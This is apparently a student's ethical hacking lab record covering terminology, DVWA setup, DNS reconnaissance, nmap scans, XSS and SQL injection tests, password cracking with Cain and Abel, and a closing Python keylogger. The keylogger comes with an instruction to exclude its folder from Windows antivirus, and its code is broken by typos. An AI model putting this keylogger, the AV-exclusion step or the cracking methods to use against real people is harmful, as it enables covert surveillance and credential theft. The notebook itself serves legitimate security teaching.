@@ -1,0 +1,1294 @@
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Module 1
+Practical.No.1
+Aim: To study the basic concepts of ethical hacking, cyber security terminology, hacker
+classifications, ethical hacking phases, and legal boundaries.
+Introduction to Ethical Hacking
+Ethical hacking is the authorized process of identifying vulnerabilities in computer systems,
+networks, and applications to improve their security. Ethical hackers work with permission
+from the organization and follow established rules and ethical guidelines.
+Unlike malicious hackers, ethical hackers document vulnerabilities and recommend
+corrective measures instead of exploiting systems for personal gain.
+Ethical hacking is widely used in:
+Banks
+Government organizations
+Educational institutions
+Healthcare
+E-commerce
+Cloud computing
+Corporate networks
+Cyber Security Terminology
+Term
+
+Description
+
+Vulnerability
+
+Weakness that may be exploited
+
+Threat
+
+Potential danger to a system
+
+Risk
+
+Probability of damage caused by a threat
+
+Exploit
+
+Technique used to take advantage of a
+vulnerability
+
+Malware
+
+Malicious software
+
+Firewall
+
+Security device that filters network traffic
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Term
+
+Description
+
+IDS
+
+Intrusion Detection System
+
+IPS
+
+Intrusion Prevention System
+
+Patch
+
+Software update that fixes vulnerabilities
+
+Authentication
+
+Verifying user identity
+
+Authorization
+
+Granting access rights
+
+Encryption
+
+Protecting data by converting it into unreadable
+form
+
+Penetration Testing
+
+Authorized security testing
+
+Types of Hacking
+1. Website Hacking
+Definition
+Website hacking is the unauthorized access to or manipulation of a website by exploiting
+security vulnerabilities in web applications or servers.
+Objectives of Attackers
+Deface websites
+Steal user information
+Modify website content
+Upload malicious files
+Disrupt online services
+Common Attack Methods
+SQL Injection (SQLi)
+Cross-Site Scripting (XSS)
+Cross-Site Request Forgery (CSRF)
+File Inclusion Attacks
+File Upload Vulnerabilities
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Example
+An attacker exploits an SQL Injection vulnerability in an online shopping website to access
+customer records stored in the database.
+Prevention
+Validate user input.
+Use prepared SQL statements.
+Keep software updated.
+Apply Web Application Firewalls (WAF).
+Conduct regular security testing.
+2. Network Hacking
+Definition
+Network hacking is the process of gaining unauthorized access to a computer network by
+exploiting weaknesses in network devices or communication protocols.
+Objectives
+Capture network traffic
+Steal sensitive information
+Disrupt communication
+Gain unauthorized access
+Common Techniques
+Packet Sniffing
+ARP Spoofing
+DNS Spoofing
+MAC Flooding
+Man-in-the-Middle (MITM) Attack
+Example
+An attacker connects to an unsecured Wi-Fi network and intercepts users' login credentials.
+Prevention
+Use firewalls.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Encrypt network communication.
+Secure Wi-Fi with WPA3.
+Enable network monitoring.
+Implement Intrusion Detection Systems (IDS).
+3. System Hacking
+Definition
+System hacking involves gaining unauthorized access to a computer system or operating
+system to control its resources or steal data.
+Objectives
+Obtain administrator privileges
+Install malware
+Access confidential files
+Disable security controls
+Common Techniques
+Password Cracking
+Privilege Escalation
+Rootkits
+Trojan Horses
+Backdoor Installation
+Example
+An attacker installs a remote access Trojan (RAT) on a victim's computer to control it
+remotely.
+Prevention
+Install security patches.
+Use antivirus software.
+Enforce strong passwords.
+Enable multi-factor authentication.
+Restrict administrative privileges.
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+4. Password Hacking
+Definition
+Password hacking is the process of obtaining or cracking passwords to gain unauthorized
+access to systems or accounts.
+Objectives
+Access user accounts
+Steal sensitive information
+Escalate privileges
+Common Techniques
+Brute Force Attack
+Dictionary Attack
+Rainbow Table Attack
+Credential Stuffing
+Keylogging
+Example
+An attacker uses a dictionary attack to guess a weak password such as "password123".
+Prevention
+Use strong, unique passwords.
+Enable Multi-Factor Authentication (MFA).
+Lock accounts after multiple failed login attempts.
+Use password managers.
+5. Email Hacking
+Definition
+Email hacking is the unauthorized access to email accounts or email communication.
+Objectives
+Read confidential emails
+Send fraudulent emails
+Steal login credentials
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Spread malware
+Common Techniques
+Phishing
+Email Spoofing
+Credential Theft
+Malware Attachments
+Example
+A user receives an email appearing to be from a bank asking them to verify account details
+through a fake website.
+Prevention
+Verify sender identities.
+Avoid suspicious links.
+Use spam filters.
+Enable MFA.
+Educate users about phishing.
+6. Wireless Hacking
+Definition
+Wireless hacking targets wireless communication networks such as Wi-Fi or Bluetooth.
+Objectives
+Gain unauthorized network access
+Intercept wireless communication
+Steal data
+Common Techniques
+Evil Twin Attack
+Rogue Access Point
+WPA Password Cracking
+Deauthentication Attack
+Example
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+An attacker creates a fake Wi-Fi hotspot with the same name as a public Wi-Fi network to
+capture users' login credentials.
+Prevention
+Use WPA3 encryption.
+Disable WPS.
+Use strong Wi-Fi passwords.
+Regularly update router firmware.
+7. Mobile Hacking
+Definition
+Mobile hacking targets smartphones and tablets to steal information or gain unauthorized
+access.
+Objectives
+Steal personal information
+Spy on users
+Install malicious applications
+Track user activity
+Common Techniques
+Malicious Mobile Apps
+SMS Phishing (Smishing)
+Bluetooth Exploits
+Spyware
+Example
+A fake banking application steals usernames, passwords, and OTPs from users.
+Prevention
+Install apps only from trusted stores.
+Keep the operating system updated.
+Avoid rooting or jailbreaking devices.
+Use mobile security software.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Types of Hackers
+1. White Hat Hacker (Ethical Hacker)
+Definition
+A White Hat Hacker is a security professional who performs authorized security testing to
+identify and fix vulnerabilities before malicious attackers can exploit them.
+Characteristics
+Works with permission.
+Follows ethical and legal guidelines.
+Conducts penetration testing.
+Reports vulnerabilities responsibly.
+Helps improve security.
+Example
+A company hires an ethical hacker to test its online banking application for security
+weaknesses.
+2. Black Hat Hacker
+Definition
+A Black Hat Hacker illegally gains access to systems with malicious intent.
+Objectives
+Steal money
+Steal confidential information
+Spread malware
+Damage systems
+Demand ransom
+Characteristics
+No authorization
+Illegal activities
+Financial or personal gain
+Causes harm
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Example
+A ransomware attacker encrypts an organization's files and demands payment for the
+decryption key.
+3. Grey Hat Hacker
+Definition
+A Grey Hat Hacker accesses systems without permission but generally does not intend to
+cause harm. They may disclose discovered vulnerabilities to the owner.
+Characteristics
+May violate laws by testing without authorization.
+Often motivated by curiosity or recognition.
+May request a reward after reporting vulnerabilities.
+Example
+A security researcher discovers a website vulnerability without prior permission and reports it
+to the organization.
+4. Script Kiddie
+Definition
+A Script Kiddie is an inexperienced hacker who uses ready-made hacking tools developed by
+others without fully understanding how they work.
+Characteristics
+Limited technical knowledge
+Relies on automated tools
+Often attacks easy targets
+May cause accidental damage
+Example
+A student downloads a password-cracking tool from the Internet and uses it without
+understanding its operation.
+5. Hacktivist
+Definition
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+A Hacktivist uses hacking techniques to support political, social, or ideological causes rather
+than for financial gain.
+Objectives
+Promote awareness
+Protest against governments or organizations
+Support social movements
+Common Activities
+Website defacement
+Data leaks
+Distributed Denial-of-Service (DDoS) attacks
+Example
+A group temporarily disables a government website to protest a new policy.
+6. Insider Hacker (Insider Threat)
+Definition
+An Insider Hacker is an employee, contractor, or authorized user who misuses legitimate
+access to harm an organization.
+Objectives
+Steal confidential data
+Leak sensitive information
+Sabotage systems
+Commit fraud
+Characteristics
+Already has authorized access
+Can bypass many security controls
+Difficult to detect
+Example
+A disgruntled employee copies confidential customer data before leaving the company.
+Ethical Hacking Methodology
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Ethical Hacking Lifecycle
+Planning & Authorization
+│
+▼
+Reconnaissance
+│
+▼
+Scanning & Enumeration
+│
+▼
+Vulnerability Analysis
+│
+▼
+Exploitation
+│
+▼
+Post-Exploitation
+│
+▼
+Reporting & Remediation
+
+Phase 1: Planning and Authorization
+Definition
+Planning and Authorization is the first phase of ethical hacking. Before starting any security
+testing, the ethical hacker must obtain written permission from the organization and define
+the scope of the assessment.
+Objectives
+Obtain official permission.
+Define the scope of testing.
+Identify systems to be tested.
+Decide the testing schedule.
+Set rules and limitations.
+Activities
+Obtain written authorization.
+Identify IP addresses, websites, or applications to be tested.
+Decide the duration of testing.
+Select the required tools.
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Example
+A company hires an ethical hacker to test only its employee portal and database server.
+Testing other systems is not allowed.
+Phase 2: Reconnaissance (Information Gathering)
+Definition
+Reconnaissance is the process of collecting information about the target before performing
+any security testing. This phase is also called Footprinting.
+Objectives
+Gather information about the target.
+Identify technologies being used.
+Discover public information.
+Understand the target environment.
+Information Collected
+Domain name
+IP address
+DNS records
+Email addresses
+Operating system
+Web technologies
+Employee information (publicly available)
+Example
+The ethical hacker discovers that a company website is hosted on an Apache server and uses
+PHP.
+Phase 3: Scanning and Enumeration
+Definition
+Scanning is the process of identifying active systems, open ports, running services, and
+network resources. Enumeration is the process of extracting additional details such as
+usernames, shared folders, and system information.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Objectives
+Identify active hosts.
+Detect open ports.
+Discover running services.
+Gather detailed system information.
+Activities
+Port scanning
+Service detection
+Operating system detection
+User enumeration
+Network mapping
+Example
+The scan identifies:
+Port 22 – SSH
+Port 80 – HTTP
+Port 443 – HTTPS
+Phase 4: Vulnerability Assessment
+Definition
+In this phase, the ethical hacker analyzes the information collected during scanning to
+identify security weaknesses in the target system.
+Objectives
+Identify vulnerabilities.
+Evaluate their severity.
+Prioritize security risks.
+Recommend corrective measures.
+Common Vulnerabilities
+Weak passwords
+Outdated software
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Missing security patches
+Misconfigured firewall
+Open network ports
+Default login credentials
+Example
+The ethical hacker finds that the web server is running an outdated version with known
+security flaws.
+Phase 5: Exploitation (Gaining Access)
+Definition
+Exploitation is the process of safely testing whether the identified vulnerabilities can actually
+be used to gain unauthorized access. This is done only within the authorized scope.
+Objectives
+Verify that vulnerabilities are real.
+Assess the level of access that can be obtained.
+Understand the possible impact.
+Activities
+Test weak passwords.
+Verify web application vulnerabilities.
+Attempt controlled access.
+Example
+The ethical hacker successfully logs into a test account using a weak password to
+demonstrate the risk.
+Phase 6: Post-Exploitation
+Definition
+Post-Exploitation begins after successful exploitation. In this phase, the ethical hacker
+evaluates what an attacker could do after gaining access to the system. The purpose is to
+assess the potential impact, not to misuse the system.
+Objectives
+Assess the level of access obtained.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Identify sensitive data that could be exposed.
+Evaluate the business impact.
+Recommend measures to prevent similar attacks.
+Activities
+Check user privileges.
+Identify accessible files and resources.
+Determine whether additional systems could be reached.
+Assess the overall impact of the compromise.
+Example
+After accessing a test account, the ethical hacker verifies whether confidential files or
+administrative functions are accessible. The findings are documented without making
+unauthorized changes.
+Phase 7: Reporting and Remediation
+Definition
+Reporting is the final phase of ethical hacking. The ethical hacker documents all findings and
+provides recommendations to help the organization improve its security.
+Objectives
+Document all vulnerabilities.
+Explain the business impact.
+Suggest corrective actions.
+Help the organization strengthen its security.
+Report Includes
+Executive Summary
+Scope of Testing
+Methodology Used
+Vulnerabilities Found
+Risk Levels
+Evidence (Screenshots or Logs)
+Recommendations
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Conclusion
+Example Recommendations
+Apply software updates.
+Use strong password policies.
+Enable Multi-Factor Authentication (MFA).
+Close unnecessary ports.
+Regularly perform security audits.
+Legal and Ethical Boundaries
+Ethical hackers must:
+Obtain written authorization before testing.
+Work only within the approved scope.
+Protect confidential information.
+Avoid damaging systems or data.
+Report all findings honestly.
+Follow responsible disclosure practices.
+Comply with applicable cyber laws and organizational policies.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.2
+AIM: To study and understand vulnerability research using xss.
+1] Clone the DVWA repository:
+Command- sudo git clone https://github.com/diginija/DVWA.git DVWA
+
+2] Move to the web server directory:
+Command- cd /var/www/html
+3] Set permissions:
+Command- chmod -R 777 DVWA2
+4] ls is used to list the files and directories in the current location:
+Command- ls
+5] Start the Apache service:
+Command- service apache2 start
+6] Enter the DVWA directory:
+Command- cd DVWA2
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+7] Using Mousepad:
+Mousepad config.inc.php
+The DVWA mousepad window will open
+The change line number 21 make the changes @ to Password
+The change line number 20 make the changes user to admin
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+8] Start MySQL Service:
+Command- systemctl start mysql
+9] Enter the MariaDB root password when prompted.
+Command- mysql -u root -p
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Mousepad php.ini
+The mousepad window will open
+Line number 866 the port status is off put the port status On
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Open the firefox
+Type this url-127.0.0.1/DVWA
+
+Username- admin
+Password- password
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Select XSS(Stored)
+Name- Sk
+Message- <script>alert(“Hello User!”)</scrpit>
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.3
+AIM: To study and understand ethical hacking lifecycle and legal boundaries in an
+ethical.
+Steps: 1] Open Google
+2]In address bar Search for WWW.WHO.IS
+3]Now WHO.IS website will open, in search type WWW.PRESTSHOP.COM
+
+4]All Information related to prestashop appear
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+DNS Record
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.4
+AIM: To Study DNS structure, record types(A, MX, NS, TXT, CNAME), WHOIS
+lookup, and ARIN databases to understand infrastructure mapping.
+Steps: 1] Open Kali Linux
+2] Perform WHOIS Lookup
+Command- whois google.com
+
+3] Find a Record
+Command- host google.com
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+4] Find MX Record
+Command – dig google.com
+
+5] Find NS Record
+Command – dig google.com NS
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+6] Find TXT Record
+Command – dig google.com TXT
+
+7] Find CNAME Record
+Command- dig www.google.com CNAME
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+8] Using nslookup
+Command- nslookup
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+9] DNS Enumeration using dnseum
+Command – dnsenum google.com
+
+10] DNS Enumeration using dnsrecon
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+11] Find IP Owner using ARIN
+Command – dig google.com
+
+Open FireFox
+Visit: https://search.arin.net
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Search the IP Address
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.5
+AIM: To study and understand network utilities: ping, traceroute, netstat and ipconfig .
+Using Nmap scanner to perform port scanning of various forms – ACK , SYN , FIN,
+NULL , XMAS.
+1.Open Command prompt and type nmap and zenmap commands.
+
+2.Conduct a SYN scan of the host scanme.nmap.org .
+First type command in command prompt then type in Zenmap GUI.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+Created By: Prakriti Vishwakarma
+
+VSC-Ethical Hacking Practical
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+Created By: Prakriti Vishwakarma
+
+VSC-Ethical Hacking Practical
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+3.Conduct FIN , NULL and XMAS scan of the host scanme.nmap.org .
+For FIN :
+
+For NULL:
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+For XMAS :
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+4. Conduct a ACK scan of the host scanme.nmap.org .
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.6
+AIM: Use Cain and Able for cracker window account password using dictionary attack
+and to decode wireless network password.
+Steps: 1] Open Cain software.
+2] Click on the Hash Calculator -> Enter the password to convert into hash -> Copy MD5
+Hash Code.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+3] Now Click on Cracker option -> select MD5 Hashes option ->Right click ->Add to list ->
+Paste the Hash code which we copied -> Click OK.
+
+4] Right click on that code -> click on Dictionary attack.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+5] A window will open-Right click- Then click on Add to list.
+6] Open Wordlist folder -> Select Wordlist text document.-> Click on open button.
+
+7] Click on Start Button. Result is displayed.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.7
+AIM: To study and understand password security and hash analysis in an ethical and
+controlled laboratory environment.
+Steps: 1] Open Crypt Tool
+2] Click on new icon,write anything for encryption.
+
+3]click encrypt/decrypt option from menu bar -> Symmetric model ->RC4
+
+4] A pop up window will appear.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+5] Click on Encrypt button you will see encrypt text as follow:
+
+6] For decryption follow the same process and click on decrypt button then you will see
+Decrypted text as follow:
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.8
+AIM: Use Wireshark Snipper to capture network traffic and analyze.
+
+1] Open Wireshark and start capturing packets on the Ethernet interface.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+2] The TCP packets will be displayed in the packet list.
+3] Select any TCP packet from the captured packets.
+4]Right-click on the selected packet.
+5]Select Follow → TCP Stream.
+6]The Follow TCP Stream window will open.
+7]Observe the TCP communication/data displayed in the window.
+8] Close the Follow TCP Stream window after observing the result.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+9] Stop the packet capture in Wireshark
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+Created By: Prakriti Vishwakarma
+
+VSC-Ethical Hacking Practical
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Module 2
+Practical.No.1
+AIM: To study and understand arp poisoning and mitm countermeasures .
+Steps: 1] Open Command Prompt
+2] Display the current ARP cache
+Command- arp -a
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+3] Clear the ARP cache
+Command- arp -d*
+
+4] Verify that the cache has been cleared
+Command- arp -a
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+5] Generate local network traffic by pinging your default gateway.
+
+6] Display the ARP cache again.
+Command- arp -a
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.2
+Aim: To study and understand dos/ddos attack .
+Steps: 1] Open Cmd and ping Command – ping 127.0.0.1
+
+2] Press Ctrl + Shift + Esc to open Task Manager
+3] Observe the CPU, Memory, Disk and Network usage and the running processes.
+4] Press Win + D to display the desktop.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+5] Open Resource Monitor from Windows Search.
+6] Observe the CPU, Disk, Network and Memory usage in Resource Monitor.
+
+7] Again open Command Prompt.
+8] Type ping 127.0.0.1 -n 20 and press Enter.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.3
+Aim: Session Hijacking and Cookie Security using Firefox
+A] Session impersonation
+Steps:1]Open Firefox.
+2]Go To Tools -> Extension->Discover Extension
+
+3] Search and install Cookie Editor.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+4] Click on cookie editor->Add to firefox
+
+5] Then Click on Cookie extension to get cookie.
+6] Open a website and Login and then click on export cookie.
+7] Click on JSON
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+B] Tamper data add-on
+Steps: 1] Install the Cookie-Editor browser extension.
+2] Open the website:
+https://httpbin.org/cookies/set/user/student
+
+3] The website will create a cookie name:
+user=student
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.4
+AIM: To study and understand web server security assessment in an ethical and
+controlled laboratory environment-SQL injection.
+1] Clone the DVWA repository:
+Command- sudo git clone https://github.com/diginija/DVWA.git DVWA
+
+2] Move to the web server directory:
+Command- cd /var/www/html
+3] Set permissions:
+Command- chmod -R 777 DVWA2
+4] ls is used to list the files and directories in the current location:
+Command- ls
+5] Start the Apache service:
+Command- service apache2 start
+6] Enter the DVWA directory:
+Command- cd DVWA2
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+7] Using Mousepad:
+Mousepad config.inc.php
+The DVWA mousepad window will open
+The change line number 21 make the changes @ to Password
+The change line number 20 make the changes user to admin
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+8] Start MySQL Service:
+Command- systemctl start mysql
+9] Enter the MariaDB root password when prompted.
+Command- mysql -u root -p
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Mousepad php.ini
+The mousepad window will open
+Line number 866 the port status is off put the port status On
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Open the firefox
+Type this url-127.0.0.1/DVWA
+
+Username- admin
+Password- password
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+From the DVWA home page, open the DVWA Security section
+Select the required security level -Low and click Submit.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+The Vulnerability: SQL Injection page will be displayed.
+Enter a test value in the input field and click Submit.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No. 5
+AIM: Use Cain and Able for cracker window account password using Brute force
+attack and to decode wireless network password.
+Steps:1]Open Cain software.
+2]Click on the Hash Calculator -> Enter the password to convert into hash -> Copy MD5
+Hash Code.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+3] Now Click on Cracker option -> select MD5 Hashes option ->Right click ->Add to list ->
+Paste the Hash code which we copied -> Click OK.
+
+4] Right click on that code -> click on Brute-Froce attack.
+
+5] A window will open-Right click- Then click on Add to list.
+6] Open Wordlist folder -> Select Wordlist text document.-> Click on open button.
+7] Click on Start Button. Result is displayed.
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+T.Y.B.Sc.CS- Sem- V
+
+VSC-Ethical Hacking Practical
+
+Practical.No.6
+AIM: Create a simple keylogger using python.
+Step: Window security: Go to virus & threat protection → Go to Exclusions→ Add your
+Folder.
+Code:
+from pynput.keyboard import Key,Listener
+import looging
+log_dir=""
+logging.basicConfig(filename=(log_dir+="key_log.txt"),level=logging.DEBUG,for
+mat='%(asctime)s:%(message)s:')
+def on_press(key):
+logging.info(str(key))
+with Listener(on_press=on_press)as listener:
+listener.join()
+OUTPUT:
+
+Created By: Prakriti Vishwakarma
+
+Roll no.121
+
+
